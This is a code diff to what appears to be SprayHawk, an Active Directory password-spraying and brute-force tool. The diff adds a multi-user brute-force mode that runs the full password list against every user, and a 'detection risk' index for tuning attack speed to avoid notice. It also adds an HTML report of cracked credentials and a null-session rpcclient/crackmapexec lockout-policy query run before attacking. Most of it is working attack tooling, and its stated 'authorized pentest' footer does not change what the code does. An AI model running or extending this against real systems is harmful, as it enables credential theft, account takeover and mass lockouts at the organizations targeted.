@@ -226,6 +226,50 @@ STRINGS = {
     "ping_label": {"en": "Ping", "az": "Ping", "tr": "Ping"},
     "ping_na": {"en": "N/A", "az": "N/A", "tr": "N/A"},
     "avg_ping": {"en": "Average ping", "az": "Orta ping", "tr": "Ortalama ping"},
+    "detection_label": {"en": "Detection Risk", "az": "Askarlanma Riski", "tr": "Tespit Riski"},
+    "html_report_written": {
+        "en": "Cyber report written to file:", "az": "Cyber hesabat fayla yazildi:",
+        "tr": "Cyber rapor dosyaya yazildi:",
+    },
+    "multiuser_label": {"en": "multi-user", "az": "cox-istifadeci", "tr": "cok-kullanici"},
+    "progress_bf_multi": {
+        "en": "Brute-force (multi-user)", "az": "Brute-force (cox-istifadeci)",
+        "tr": "Brute-force (cok-kullanici)",
+    },
+    "warn_multiuser": {
+        "en": "WARNING: -MU multi-user brute force tries the full password list against EVERY user. "
+              "Very high lockout risk - use only with --lockout-threshold.",
+        "az": "DIQQET: -MU cox-istifadeci brute force HER bir istifadeciye qarsi tam parol siyahisini "
+              "sinayir. Cox yuksek lockout riski - yalniz --lockout-threshold ile istifade et.",
+        "tr": "DIKKAT: -MU cok-kullanici brute force HER kullaniciya karsi tam sifre listesini dener. "
+              "Cok yuksek lockout riski - yalnizca --lockout-threshold ile kullanin.",
+    },
+    "account_locked_skip": {
+        "en": "{u}: ACCOUNT LOCKED - skipping to next user.",
+        "az": "{u}: HESAB KILIDLENDI - novbeti istifadeciye kecilir.",
+        "tr": "{u}: HESAP KILITLENDI - sonraki kullaniciya geciliyor.",
+    },
+    "threshold_reached_skip": {
+        "en": "{u}: Approaching lockout threshold ({c}/{t}) - skipping to next user.",
+        "az": "{u}: Lockout threshold-a yaxinlasildi ({c}/{t}) - novbeti istifadeciye kecilir.",
+        "tr": "{u}: Lockout esigine yaklasildi ({c}/{t}) - sonraki kullaniciya geciliyor.",
+    },
+    "policy_check_rule": {
+        "en": "AD Lockout Policy Check", "az": "AD Lockout Policy Yoxlanisi", "tr": "AD Lockout Policy Kontrolu",
+    },
+    "policy_check_note": {
+        "en": "[*] Review the badPwdCount/lockout duration above before choosing --lockout-threshold.",
+        "az": "[*] --lockout-threshold sechmezden evvel yuxaridaki badPwdCount/lockout muddetine bax.",
+        "tr": "[*] --lockout-threshold secmeden once yukaridaki badPwdCount/lockout suresine bakin.",
+    },
+    "policy_check_unavailable": {
+        "en": "[!] Could not query lockout policy (crackmapexec/rpcclient not found or no response). "
+              "Proceeding without this info - use --lockout-threshold conservatively.",
+        "az": "[!] Lockout policy sorgulana bilmedi (crackmapexec/rpcclient tapilmadi ve ya cavab yoxdur). "
+              "Bu melumat olmadan davam edilir - --lockout-threshold-u ehtiyatla sec.",
+        "tr": "[!] Lockout policy sorgulanamadi (crackmapexec/rpcclient bulunamadi ya da yanit yok). "
+              "Bu bilgi olmadan devam ediliyor - --lockout-threshold degerini temkinli secin.",
+    },
 }
 
 
@@ -281,15 +325,161 @@ def get_ping_ms(host, timeout=1):
 
 
 def ping_icon_and_color(ping_ms):
-    """Ping deyerine gore ikon ve reng qaytarir (yaxsi/orta/pis)."""
+    """
+    Ping deyerine gore wifi-sekilli sinyal ikonu ve reng qaytarir.
+    Ikon adi Unicode block-simvollardan qurulur (emoji deyil), buna gore
+    rich onu istenilen rengde (yesil/sari/qirmizi) boyaya bilir.
+    """
+    WIFI_FULL = "●●●"    # ●●●  - tam siqnal
+    WIFI_MED = "●●○"     # ●●○  - orta siqnal
+    WIFI_LOW = "●○○"     # ●○○  - zeif siqnal
+    WIFI_NONE = "○○○"    # ○○○  - siqnal yoxdur
+
     if ping_ms is None:
-        return "\U0001F4E1", "dim"
+        return WIFI_NONE, "dim"
     if ping_ms < 50:
-        return "\U0001F7E2", "green"
+        return WIFI_FULL, "green"
     elif ping_ms < 150:
-        return "\U0001F7E1", "yellow"
+        return WIFI_MED, "yellow"
     else:
-        return "\U0001F534", "red"
+        return WIFI_LOW, "red"
+
+
+def print_glitch_banner(lang, frames=6, delay=0.045):
+    """Banner-i qisa 'glitch' effekti ile ekrana cixarir (Cyberpunk stil)."""
+    raw_lines = [
+        "   _____ ____  ____  ___ __  ___ __ __ ___    _       __",
+        "  / ___// __ \\/ __ \\/   /  |/  // // // //   |  |     / /",
+        "  \\__ \\/ /_/ / /_/ / /| /|_/ // //_// // //| |  | /| / / ",
+        " ___/ / ____/ _, _/ ___ /  / // __  // // ___ |  |/ |/ /  ",
+        "/____/_/   /_/ |_/_/  |_|  /_/_/ /_/_/_//_/  |_|  |__/",
+    ]
+    glitch_chars = "!@#$%&*<>/\\|~^01"
+    colors = ["bright_green", "bright_cyan", "bright_magenta", "cyan"]
+
+    try:
+        with Live(console=console, refresh_per_second=30, transient=True) as live:
+            for frame in range(frames):
+                out = Text()
+                color = random.choice(colors)
+                intensity = max(0.0, 1.0 - frame / max(1, frames - 1))
+                for line in raw_lines:
+                    chars = list(line)
+                    for i, ch in enumerate(chars):
+                        if ch != " " and random.random() < intensity * 0.35:
+                            chars[i] = random.choice(glitch_chars)
+                    out.append("".join(chars) + "\n", style=f"bold {color}")
+                live.update(out)
+                time.sleep(delay)
+    except Exception:
+        pass
+
+    console.print(get_banner(lang))
+
+
+def compute_detection_index(stats, args):
+    """
+    Sadelesdirilmis 'Detection Probability Index' (0-100%).
+    Real WAF/SIEM elaqesi yoxdur - delay, jitter, xeta ve suret esasinda
+    hevristik bir gostericidir, yalniz vizual/tehlil meqsedlidir.
+    """
+    delay = getattr(args, "delay", 1.0) or 0.0
+    jitter = getattr(args, "jitter", 0.0) or 0.0
+    rate = stats.get("rate", 0.0) or 0.0
+    errors = stats.get("errors", 0)
+    attempts = max(1, stats.get("attempts", 1))
+
+    speed_score = min(60.0, rate * 12.0)
+    delay_relief = min(35.0, (delay + jitter) * 10.0)
+    error_score = min(25.0, (errors / attempts) * 100 * 0.5)
+
+    index = speed_score + error_score - delay_relief
+    return max(0.0, min(100.0, index))
+
+
+def detection_index_color(index):
+    if index < 25:
+        return "green"
+    elif index < 60:
+        return "yellow"
+    else:
+        return "red"
+
+
+def write_html_report(path, valid_creds, locked_accounts, disabled_accounts, stats, elapsed, lang, mode_name):
+    """Netice ve tapintilari qaranliq temali (Cyber) HTML hesabata yazir."""
+    detection = stats.get("detection_index")
+    detection_str = f"{detection:.0f}%" if detection is not None else "N/A"
+    avg_ping = None
+    if stats.get("ping_samples"):
+        avg_ping = sum(stats["ping_samples"]) / len(stats["ping_samples"])
+
+    def esc(s):
+        return (str(s).replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;"))
+
+    rows_valid = "".join(
+        f"<tr><td>{esc(u)}</td><td>{esc(p)}</td><td>{esc(pr)}</td></tr>"
+        for u, p, pr in valid_creds
+    ) or "<tr><td colspan='3' class='dim'>No valid credentials found.</td></tr>"
+
+    locked_str = ", ".join(locked_accounts) if locked_accounts else "-"
+    disabled_str = ", ".join(disabled_accounts) if disabled_accounts else "-"
+
+    html = f"""<!DOCTYPE html>
+<html lang="{lang}">
+<head>
+<meta charset="utf-8">
+<title>SprayHawk Cyber Report</title>
+<style>
+  body {{ background:#0a0e14; color:#c9d1d9; font-family: 'Consolas','Courier New',monospace; padding:32px; }}
+  h1 {{ color:#39ff14; text-shadow:0 0 8px #39ff14; letter-spacing:2px; }}
+  .meta {{ color:#7ee787; margin-bottom:24px; }}
+  .grid {{ display:grid; grid-template-columns: repeat(auto-fit,minmax(180px,1fr)); gap:16px; margin-bottom:32px; }}
+  .card {{ background:#111722; border:1px solid #1f2733; border-radius:8px; padding:16px; box-shadow:0 0 12px rgba(57,255,20,0.08); }}
+  .card .label {{ color:#8b949e; font-size:12px; text-transform:uppercase; letter-spacing:1px; }}
+  .card .value {{ font-size:26px; font-weight:bold; color:#39ff14; margin-top:4px; }}
+  table {{ width:100%; border-collapse:collapse; margin-bottom:24px; }}
+  th, td {{ border:1px solid #1f2733; padding:8px 12px; text-align:left; }}
+  th {{ background:#131a24; color:#39ff14; }}
+  tr:nth-child(even) {{ background:#0e131c; }}
+  .dim {{ color:#6e7681; font-style:italic; }}
+  .badge-red {{ color:#ff4d4d; }}
+  .badge-yellow {{ color:#e3b341; }}
+  .badge-green {{ color:#39ff14; }}
+  footer {{ margin-top:40px; color:#484f58; font-size:12px; }}
+</style>
+</head>
+<body>
+  <h1>&#9889; SprayHawk // Cyber Ops Report</h1>
+  <div class="meta">Mode: {esc(mode_name)} &nbsp;|&nbsp; Generated: {esc(datetime.now().isoformat(timespec='seconds'))}</div>
+
+  <div class="grid">
+    <div class="card"><div class="label">Total Attempts</div><div class="value">{stats.get('attempts', 0)}</div></div>
+    <div class="card"><div class="label">Valid Credentials</div><div class="value">{len(valid_creds)}</div></div>
+    <div class="card"><div class="label">Locked Accounts</div><div class="value">{len(locked_accounts)}</div></div>
+    <div class="card"><div class="label">Disabled Accounts</div><div class="value">{len(disabled_accounts)}</div></div>
+    <div class="card"><div class="label">Elapsed Time</div><div class="value">{elapsed:.1f}s</div></div>
+    <div class="card"><div class="label">Avg Rate</div><div class="value">{stats.get('rate', 0.0):.2f}/s</div></div>
+    <div class="card"><div class="label">Avg Ping</div><div class="value">{f'{avg_ping:.0f} ms' if avg_ping is not None else 'N/A'}</div></div>
+    <div class="card"><div class="label">Detection Risk</div><div class="value">{detection_str}</div></div>
+  </div>
+
+  <h3>Valid Credentials</h3>
+  <table>
+    <tr><th>Username</th><th>Password</th><th>Protocol</th></tr>
+    {rows_valid}
+  </table>
+
+  <p><strong>Locked accounts:</strong> {esc(locked_str)}</p>
+  <p><strong>Disabled accounts:</strong> {esc(disabled_str)}</p>
+
+  <footer>Generated by SprayHawk &mdash; for authorized pentest/CTF/lab use only.</footer>
+</body>
+</html>
+"""
+    with open(path, "w", encoding="utf-8") as f:
+        f.write(html)
+    console.print(f"[bold green][+] {t('html_report_written', lang)} {path}[/bold green]")
 
 
 # ---------------------------------------------------------------------------
@@ -396,6 +586,10 @@ def make_stats_panel(stats, lang):
     icon, color = ping_icon_and_color(ping_ms)
     ping_text = f"{ping_ms:.0f} ms" if ping_ms is not None else t("ping_na", lang)
     table.add_row(f"[{color}]{icon} {t('ping_label', lang)}:[/{color}]", f"[{color}]{ping_text}[/{color}]")
+    det_index = stats.get("detection_index")
+    if det_index is not None:
+        det_color = detection_index_color(det_index)
+        table.add_row(f"[{det_color}]{t('detection_label', lang)}:[/{det_color}]", f"[{det_color}]{det_index:.0f}%[/{det_color}]")
     table.add_row(f"[cyan]{t('attempts_label', lang)}:[/cyan]", f"{stats['attempts']}/{stats['total']}")
     table.add_row(f"[green]{t('valid_label', lang)}:[/green]", f"{stats['valid']}")
     table.add_row(f"[yellow]{t('locked_label', lang)}:[/yellow]", f"{stats['locked']}")
@@ -438,6 +632,10 @@ def print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, 
     if ping_samples:
         avg_ping = sum(ping_samples) / len(ping_samples)
         summary_table.add_row(t("avg_ping", lang), f"{avg_ping:.0f} ms")
+    det_index = stats.get("detection_index")
+    if det_index is not None:
+        det_color = detection_index_color(det_index)
+        summary_table.add_row(t("detection_label", lang), f"[{det_color}]{det_index:.0f}%[/{det_color}]")
     console.print(summary_table)
 
     if valid_creds:
@@ -465,6 +663,7 @@ def print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, 
 # REJIM 1: PASSWORD SPRAY (--ps)
 # ---------------------------------------------------------------------------
 def run_password_spray(args, protocols, lang):
+    mode_name = t("mode_ps_name", lang)
     users = load_lines(args.userlist, lang)
     passwords = [args.password] if args.password else load_lines(args.passwordlist, lang)
     total_attempts = len(users) * len(passwords) * len(protocols)
@@ -513,6 +712,7 @@ def run_password_spray(args, protocols, lang):
                     stats["attempts"] += 1
                     elapsed = time.time() - start_time
                     stats["rate"] = stats["attempts"] / elapsed if elapsed > 0 else 0
+                    stats["detection_index"] = compute_detection_index(stats, args)
 
                     if status == "success":
                         valid_creds.append((username, password, protocol)); stats["valid"] += 1
@@ -540,6 +740,8 @@ def run_password_spray(args, protocols, lang):
                         print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, start_time, lang)
                         if args.output:
                             export_results(args.output, valid_creds, locked_accounts, disabled_accounts, lang)
+                        if args.html_report:
+                            write_html_report(args.html_report, valid_creds, locked_accounts, disabled_accounts, stats, time.time() - start_time, lang, mode_name)
                         return
 
                     time.sleep(args.delay + random.uniform(0, args.jitter))
@@ -551,27 +753,36 @@ def run_password_spray(args, protocols, lang):
     print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, start_time, lang)
     if args.output:
         export_results(args.output, valid_creds, locked_accounts, disabled_accounts, lang)
+    if args.html_report:
+        write_html_report(args.html_report, valid_creds, locked_accounts, disabled_accounts, stats, time.time() - start_time, lang, mode_name)
 
 
 # ---------------------------------------------------------------------------
 # REJIM 2: BRUTE FORCE (--bf)
 # ---------------------------------------------------------------------------
 def run_brute_force(args, protocols, lang):
-    if not args.username:
+    mode_name = t("mode_bf_name", lang)
+
+    multiuser_mode = bool(getattr(args, "multiuser", None))
+    if not args.username and not multiuser_mode:
         console.print(f"[bold red]{t('err_bf_needs_user', lang)}[/bold red]")
         sys.exit(1)
 
+    usernames = load_lines(args.multiuser, lang) if multiuser_mode else [args.username]
     passwords = load_lines(args.passwordlist, lang)
-    total_attempts = len(passwords) * len(protocols)
+    total_attempts = len(passwords) * len(protocols) * len(usernames)
 
     threshold_display = args.lockout_threshold if args.lockout_threshold else t("unknown_careful", lang)
+    target_display = f"{len(usernames)} ({t('multiuser_label', lang)})" if multiuser_mode else args.username
     console.print(Panel.fit(
-        f"[bold]{t('target_user_label', lang)}:[/bold] {args.username}   "
+        f"[bold]{t('target_user_label', lang)}:[/bold] {target_display}   "
         f"[bold]{t('passwords_label', lang)}:[/bold] {len(passwords)}   "
         f"[bold]{t('lockout_threshold_label', lang)}:[/bold] {threshold_display}",
         title=f"[bold red]{t('bf_panel_title', lang)}[/bold red]", border_style="red",
     ))
 
+    if multiuser_mode:
+        console.print(f"[bold yellow]{t('warn_multiuser', lang)}[/bold yellow]")
     if not args.lockout_threshold:
         console.print(f"[bold yellow]{t('warn_no_threshold', lang)}[/bold yellow]")
 
@@ -581,14 +792,16 @@ def run_brute_force(args, protocols, lang):
     if stats["ping_ms"] is not None:
         stats["ping_samples"].append(stats["ping_ms"])
     start_time = time.time()
-    consecutive_fails = 0
 
     progress = Progress(
         SpinnerColumn(style="red"), TextColumn("[bold red]{task.description}"),
         BarColumn(bar_width=40, complete_style="red", finished_style="bold red"),
         MofNCompleteColumn(), TextColumn("*"), TimeElapsedColumn(), TextColumn("*"), TimeRemainingColumn(),
     )
-    task = progress.add_task(f"{t('progress_bf', lang)}: {args.username}", total=total_attempts)
+    task_label = t("progress_bf_multi", lang) if multiuser_mode else f"{t('progress_bf', lang)}: {args.username}"
+    task = progress.add_task(task_label, total=total_attempts)
+
+    stop_all = {"flag": False}
 
     with Live(console=console, refresh_per_second=6) as live:
         def render():
@@ -603,66 +816,83 @@ def run_brute_force(args, protocols, lang):
 
         live.update(render())
 
-        for password in passwords:
-            for protocol in protocols:
-                status, detail = PROTOCOL_HANDLERS[protocol](args.dc, args.domain, args.username, password)
-                stats["attempts"] += 1
-                elapsed = time.time() - start_time
-                stats["rate"] = stats["attempts"] / elapsed if elapsed > 0 else 0
+        for username in usernames:
+            if stop_all["flag"]:
+                break
+            consecutive_fails = 0
+            if multiuser_mode:
+                progress.update(task, description=f"{t('progress_bf', lang)}: {username}")
 
-                if status == "success":
-                    valid_creds.append((args.username, password, protocol)); stats["valid"] += 1
-                    consecutive_fails = 0
-                elif status == "locked":
-                    locked_accounts.append(args.username); stats["locked"] += 1
-                    progress.update(task, completed=total_attempts)
+            for password in passwords:
+                if stop_all["flag"]:
+                    break
+                for protocol in protocols:
+                    status, detail = PROTOCOL_HANDLERS[protocol](args.dc, args.domain, username, password)
+                    stats["attempts"] += 1
+                    elapsed = time.time() - start_time
+                    stats["rate"] = stats["attempts"] / elapsed if elapsed > 0 else 0
+                    stats["detection_index"] = compute_detection_index(stats, args)
+
+                    if status == "success":
+                        valid_creds.append((username, password, protocol)); stats["valid"] += 1
+                        consecutive_fails = 0
+                    elif status == "locked":
+                        locked_accounts.append(username); stats["locked"] += 1
+                        consecutive_fails = 0
+                        if not multiuser_mode:
+                            progress.update(task, completed=total_attempts)
+                            live.update(render())
+                            console.print(f"[bold red]{t('account_locked_stop', lang)}[/bold red]")
+                            stop_all["flag"] = True
+                            break
+                        else:
+                            console.print(f"[yellow]{t('account_locked_skip', lang, u=username)}[/yellow]")
+                            break
+                    elif status == "disabled":
+                        disabled_accounts.append(username); stats["disabled"] += 1
+                    elif status == "error":
+                        stats["errors"] += 1
+                    else:
+                        consecutive_fails += 1
+
+                    if stats["attempts"] % 5 == 0:
+                        new_ping = get_ping_ms(args.dc)
+                        stats["ping_ms"] = new_ping
+                        if new_ping is not None:
+                            stats["ping_samples"].append(new_ping)
+
+                    progress.update(task, advance=1)
                     live.update(render())
-                    console.print(f"[bold red]{t('account_locked_stop', lang)}[/bold red]")
-                    print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, start_time, lang)
-                    if args.output:
-                        export_results(args.output, valid_creds, locked_accounts, disabled_accounts, lang)
-                    return
-                elif status == "disabled":
-                    disabled_accounts.append(args.username); stats["disabled"] += 1
-                elif status == "error":
-                    stats["errors"] += 1
-                else:
-                    consecutive_fails += 1
 
-                if stats["attempts"] % 5 == 0:
-                    new_ping = get_ping_ms(args.dc)
-                    stats["ping_ms"] = new_ping
-                    if new_ping is not None:
-                        stats["ping_samples"].append(new_ping)
+                    if args.lockout_threshold and consecutive_fails >= (args.lockout_threshold - 1):
+                        remaining = total_attempts - stats["attempts"]
+                        if not multiuser_mode:
+                            progress.update(task, completed=total_attempts)
+                            live.update(render())
+                            console.print(
+                                f"[bold yellow]{t('threshold_reached', lang, c=consecutive_fails, t=args.lockout_threshold)}[/bold yellow]"
+                            )
+                            stop_all["flag"] = True
+                        else:
+                            console.print(
+                                f"[yellow]{t('threshold_reached_skip', lang, u=username, c=consecutive_fails, t=args.lockout_threshold)}[/yellow]"
+                            )
+                        break
 
-                progress.update(task, advance=1)
-                live.update(render())
+                    if status == "success" and args.stop_on_success:
+                        progress.update(task, completed=total_attempts)
+                        live.update(render())
+                        console.print(f"[dim]{t('stop_on_success_msg', lang)}[/dim]")
+                        stop_all["flag"] = True
+                        break
 
-                if args.lockout_threshold and consecutive_fails >= (args.lockout_threshold - 1):
-                    progress.update(task, completed=total_attempts)
-                    live.update(render())
-                    console.print(
-                        f"[bold yellow]{t('threshold_reached', lang, c=consecutive_fails, t=args.lockout_threshold)}[/bold yellow]"
-                    )
-                    print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, start_time, lang)
-                    if args.output:
-                        export_results(args.output, valid_creds, locked_accounts, disabled_accounts, lang)
-                    return
-
-                if status == "success" and args.stop_on_success:
-                    progress.update(task, completed=total_attempts)
-                    live.update(render())
-                    console.print(f"[dim]{t('stop_on_success_msg', lang)}[/dim]")
-                    print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, start_time, lang)
-                    if args.output:
-                        export_results(args.output, valid_creds, locked_accounts, disabled_accounts, lang)
-                    return
-
-                time.sleep(args.delay + random.uniform(0, args.jitter))
+                    time.sleep(args.delay + random.uniform(0, args.jitter))
 
     print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, start_time, lang)
     if args.output:
         export_results(args.output, valid_creds, locked_accounts, disabled_accounts, lang)
+    if args.html_report:
+        write_html_report(args.html_report, valid_creds, locked_accounts, disabled_accounts, stats, time.time() - start_time, lang, mode_name)
 
 
 # ---------------------------------------------------------------------------
@@ -674,6 +904,50 @@ HYDRA_LINE_RE = re.compile(
 )
 HYDRA_ATTEMPT_RE = re.compile(r"\[ATTEMPT\].*?-\s*(\d+)\s+of\s+(\d+)")
 HYDRA_TOTAL_TRIES_RE = re.compile(r"(\d+)\s+login\s+tries")
+
+
+def check_lockout_policy(dc_ip, domain, lang):
+    """
+    Hucumdan evvel DC-nin AD lockout policy-sini (bad password count, observation
+    window ve s.) sorgulamaga calisir. Bu, YALNIZ informativdir - heç bir hucumu
+    bloklamir, netice tapilmasa/alet yoxdursa sessizce keçilir.
+    Once crackmapexec (--pass-pol) yoxlanir, tapilmasa rpcclient (getdompwinfo).
+    """
+    console.print(Rule(f"[bold blue]{t('policy_check_rule', lang)}[/bold blue]", style="blue"))
+
+    cme_path = shutil.which("crackmapexec") or shutil.which("cme") or shutil.which("nxc")
+    if cme_path:
+        try:
+            result = subprocess.run(
+                [cme_path, "smb", dc_ip, "--pass-pol"],
+                capture_output=True, text=True, timeout=15,
+            )
+            output = (result.stdout or "").strip()
+            if output:
+                console.print(Panel(output, title=f"[bold blue]{cme_path.split('/')[-1]} --pass-pol[/bold blue]",
+                                     border_style="blue", box=box.ROUNDED))
+                console.print(f"[dim]{t('policy_check_note', lang)}[/dim]\n")
+                return
+        except Exception:
+            pass
+
+    rpc_path = shutil.which("rpcclient")
+    if rpc_path:
+        try:
+            result = subprocess.run(
+                [rpc_path, "-U", "", "-N", dc_ip, "-c", "getdompwinfo"],
+                capture_output=True, text=True, timeout=10,
+            )
+            output = (result.stdout or result.stderr or "").strip()
+            if output:
+                console.print(Panel(output, title="[bold blue]rpcclient getdompwinfo[/bold blue]",
+                                     border_style="blue", box=box.ROUNDED))
+                console.print(f"[dim]{t('policy_check_note', lang)}[/dim]\n")
+                return
+        except Exception:
+            pass
+
+    console.print(f"[dim]{t('policy_check_unavailable', lang)}[/dim]\n")
 
 
 def run_hydra_brute_force(args, lang):
@@ -761,6 +1035,8 @@ def run_hydra_brute_force(args, lang):
     print_final_summary(valid_creds, [], [], stats, start_time, lang)
     if args.output:
         export_results(args.output, valid_creds, [], [], lang)
+    if args.html_report:
+        write_html_report(args.html_report, valid_creds, [], [], stats, time.time() - start_time, lang, 'HYDRA BRUTE FORCE')
 
 
 # ---------------------------------------------------------------------------
@@ -786,6 +1062,9 @@ def main():
 
     parser.add_argument("-U", "--userlist", help="Username list file")
     parser.add_argument("-u", "--username", help="Single target user (for --bf)")
+    parser.add_argument("-MU", "--multiuser", metavar="USERLIST",
+                         help="Multi-user brute force: run --bf's full password list against every "
+                              "user in this file (HIGH lockout risk, use with --lockout-threshold)")
 
     parser.add_argument("-P", "--passwordlist", help="Password list file")
     parser.add_argument("-p", "--password", help="Single password")
@@ -801,6 +1080,11 @@ def main():
     parser.add_argument("--lockout-threshold", type=int, help="AD lockout threshold")
     parser.add_argument("--stop-on-success", action="store_true", help="Stop after first success")
     parser.add_argument("-o", "--output", help="Export results (.csv/.json)")
+    parser.add_argument("--html-report", help="Write a dark-themed Cyber HTML report to this path")
+    parser.add_argument("--no-glitch", action="store_true", help="Disable the glitch banner intro animation")
+    parser.add_argument("--check-policy", action="store_true",
+                         help="Query the DC's lockout policy (crackmapexec/rpcclient) before attacking, "
+                              "informational only - never blocks the attack")
     parser.add_argument("-v", "--verbose", action="store_true", help="Show all attempts")
 
     args = parser.parse_args()
@@ -810,7 +1094,10 @@ def main():
     if args.smb: protocols.append("SMB")
     if args.ldap: protocols.append("LDAP")
 
-    console.print(get_banner(lang))
+    if args.no_glitch:
+        console.print(get_banner(lang))
+    else:
+        print_glitch_banner(lang)
     console.print(Rule(style="cyan"))
 
     if args.ps:
@@ -825,6 +1112,8 @@ def main():
             console.print(f"[bold red]{t('err_bf_needs_proto', lang)}[/bold red]"); sys.exit(1)
         if not args.passwordlist:
             console.print(f"[bold red]{t('err_bf_needs_passlist', lang)}[/bold red]"); sys.exit(1)
+        if not args.username and not args.multiuser:
+            console.print(f"[bold red]{t('err_bf_needs_user', lang)}[/bold red]"); sys.exit(1)
     else:
         mode = "hbf"
         if not args.userlist:
@@ -838,6 +1127,9 @@ def main():
     )
     console.print(Rule(style="cyan"))
     console.print()
+
+    if args.check_policy:
+        check_lockout_policy(args.dc, args.domain, lang)
 
     try:
         if mode == "ps":
